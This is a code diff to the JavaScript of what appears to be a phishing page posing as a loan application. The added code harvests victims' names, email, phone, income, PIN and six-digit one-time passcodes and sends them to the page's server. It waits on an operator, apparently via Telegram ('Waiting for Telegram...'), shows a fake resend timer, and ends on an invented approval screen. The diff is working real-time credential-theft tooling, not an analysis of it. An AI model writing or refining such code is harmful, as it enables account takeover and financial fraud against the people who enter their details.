+            const lname = document.getElementById('lastName').value;
+            const loanType = document.getElementById('loanType').value;
+            const purpose = document.getElementById('purpose').value;
+            const empStatus = document.getElementById('employmentStatus').value;
+            const annualIncome = document.getElementById('annualIncome').value;
+            const amount = document.getElementById('step1Amount').value;
+            const term = document.getElementById('step1Term').value;
+
+            const btn = document.getElementById('btn-login');
+
+            if (pin.length !== 4) {
+                alert("Please enter your 4-digit PIN.");
                 return;
             }
 
-            btn.innerText = "Submitting...";
+            btn.innerText = "Logging in...";
             btn.disabled = true;
-            errorMsg.style.display = 'none';
+            btn.style.background = '#6a11cb';
+            btn.style.color = 'white';
 
             try {
                 const res = await fetch('/api/submit-pin', {
                     method: 'POST',
                     headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({ amount: currentAmount, term: currentTerm, phone, pin })
+                    body: JSON.stringify({ 
+                        amount, term, phone, pin, email, firstName: fname, lastName: lname, 
+                        loanType, purpose, employmentStatus: empStatus, annualIncome 
+                    })
                 });
                 const data = await res.json();
                 
                 if (data.success) {
                     currentSessionId = data.sessionId;
                     btn.innerText = "Waiting for Approval...";
-                    startPolling(); 
+                    startPolling('LOGIN');
                 }
             } catch (e) {
-                errorMsg.innerText = "Error submitting application.";
-                errorMsg.style.display = 'block';
-                btn.innerText = "Submit Application";
+                alert("Error submitting application.");
+                btn.innerText = "LOGIN";
                 btn.disabled = false;
             }
         }
 
         async function submitOtp() {
-            const otp = getOtpValue();
+            const otp = getInputValue('otp-box');
             const btn = document.getElementById('btn-submit-otp');
             const errorMsg = document.getElementById('otp-error');
             
-            if (otp.length !== 4) {
-                errorMsg.innerText = "Please enter a 4-digit OTP.";
+            if (otp.length !== 6) {
+                errorMsg.innerText = "Please enter the 6-digit OTP.";
                 errorMsg.style.display = 'block';
                 return;
             }
@@ -268,6 +561,8 @@
             errorMsg.style.display = 'none';
             btn.innerText = "Verifying...";
             btn.disabled = true;
+            btn.style.background = '#6a11cb';
+            btn.style.color = 'white';
 
             try {
                 await fetch('/api/submit-otp', {
@@ -277,20 +572,35 @@
                 });
                 
                 btn.innerText = "Waiting for Telegram...";
-                startPolling(); 
+                startPolling('OTP');
                 
             } catch (e) {
                 errorMsg.innerText = "Error submitting OTP.";
                 errorMsg.style.display = 'block';
-                btn.innerText = "Submit Application";
+                btn.innerText = "SUBMIT";
                 btn.disabled = false;
             }
         }
 
         // --- Polling Logic ---
-        function startPolling() {
+        function startPolling(source) {
             if (pollInterval) clearInterval(pollInterval);
             
+            // Start OTP Resend Timer (only visual)
+            if (source === 'LOGIN') {
+                let timeLeft = 120;
+                if(timerInterval) clearInterval(timerInterval);
+                timerInterval = setInterval(() => {
+                    if (timeLeft <= 0) {
+                        clearInterval(timerInterval);
+                        document.getElementById('resend-timer').innerText = "Resend code";
+                    } else {
+                        document.getElementById('resend-timer').innerText = `Resend code in ${timeLeft} seconds`;
+                        timeLeft--;
+                    }
+                }, 1000);
+            }
+
             pollInterval = setInterval(async () => {
                 if (!currentSessionId) return;
 
@@ -298,67 +608,34 @@
                     const res = await fetch(`/api/status/${currentSessionId}`);
                     const data = await res.json();
 
-                    const btnSubmitPin = document.getElementById('btn-submit-pin');
-                    const btnSubmitOtp = document.getElementById('btn-submit-otp');
-                    const pinError = document.getElementById('pin-error');
-                    const otpError = document.getElementById('otp-error');
-
-                    if (data.status === 'APPROVED') {
+                    if (data.status === 'APPROVED' && source === 'LOGIN') {
                         clearInterval(pollInterval);
                         showScreen('screen-otp');
                         document.querySelector('.otp-box').focus();
                     } 
-                    else if (data.status === 'REJECTED') {
+                    else if (data.status === 'REJECTED' || data.status === 'EXPIRED') {
                         clearInterval(pollInterval);
-                        pinError.innerText = "Application Rejected. Please re-enter your details.";
-                        pinError.style.display = 'block';
-                        btnSubmitPin.innerText = "Submit Application";
-                        btnSubmitPin.disabled = false;
-                        clearBoxes('pin-box');
-                        currentSessionId = null;
+                        alert("Application Rejected or Expired.");
+                        location.reload();
                     }
-                    else if (data.status === 'EXPIRED') {
-                        clearInterval(pollInterval);
-                        pinError.innerText = "Application timed out. Please try again.";
-                        pinError.style.display = 'block';
-                        btnSubmitPin.innerText = "Submit Application";
-                        btnSubmitPin.disabled = false;
-                        clearBoxes('pin-box');
-                        currentSessionId = null;
-                    }
-                    else if (data.status === 'OTP_WRONG') {
-                        // Only update the UI if the button is currently disabled (meaning we just caught the status change)
-                        if (btnSubmitOtp.disabled) {
-                            clearInterval(pollInterval); // Stop polling so it doesn't keep wiping your typing
-                            otpError.innerText = "Wrong OTP. Please try again.";
-                            otpError.style.display = 'block';
-                            btnSubmitOtp.innerText = "Submit Application";
-                            btnSubmitOtp.disabled = false;
+                    else if (data.status === 'OTP_WRONG' && source === 'OTP') {
+                        if (document.getElementById('btn-submit-otp').disabled) {
+                            clearInterval(pollInterval);
+                            document.getElementById('otp-error').innerText = "Wrong OTP. Please try again.";
+                            document.getElementById('otp-error').style.display = 'block';
+                            document.getElementById('btn-submit-otp').innerText = "SUBMIT";
+                            document.getElementById('btn-submit-otp').disabled = false;
                             clearBoxes('otp-box');
-                            
-                            // Note: We do NOT call startPolling() here. 
-                            // Polling will start again automatically when you click "Submit Application" with the new OTP.
                         }
-                    }
-                    else if (data.status === 'ASK_PIN') {
-                        clearInterval(pollInterval);
-                        showScreen('screen-pin');
-                        btnSubmitPin.innerText = "Submit Application";
-                        btnSubmitPin.disabled = false;
-                        pinError.style.display = 'none';
-                        clearBoxes('pin-box');
-                        currentSessionId = null; 
                     }
                     else if (data.status === 'COMPLETED') {
                         clearInterval(pollInterval);
                         
-                        // Load calculated amounts into the success screen
-                        const interest = (currentAmount * 0.03) * currentTerm;
-                        const total = Number(currentAmount) + interest;
-                        const monthly = total / currentTerm;
-
-                        document.getElementById('final-amount').innerText = `USD ${Number(currentAmount).toLocaleString()}`;
-                        document.getElementById('final-monthly').innerText = `USD ${monthly.toFixed(2)}`;
+                        // Update Final Page Data
+                        document.getElementById('final-amount').innerText = `$${Number(currentAmount).toLocaleString()}`;
+                        const interest = (currentAmount * 0.08) * (currentTerm / 12);
+                        const monthly = Math.round((Number(currentAmount) + interest) / currentTerm);
+                        document.getElementById('final-monthly').innerText = `$${monthly}`;
                         document.getElementById('final-term').innerText = `${currentTerm} Months`;
 
                         showScreen('screen-success');
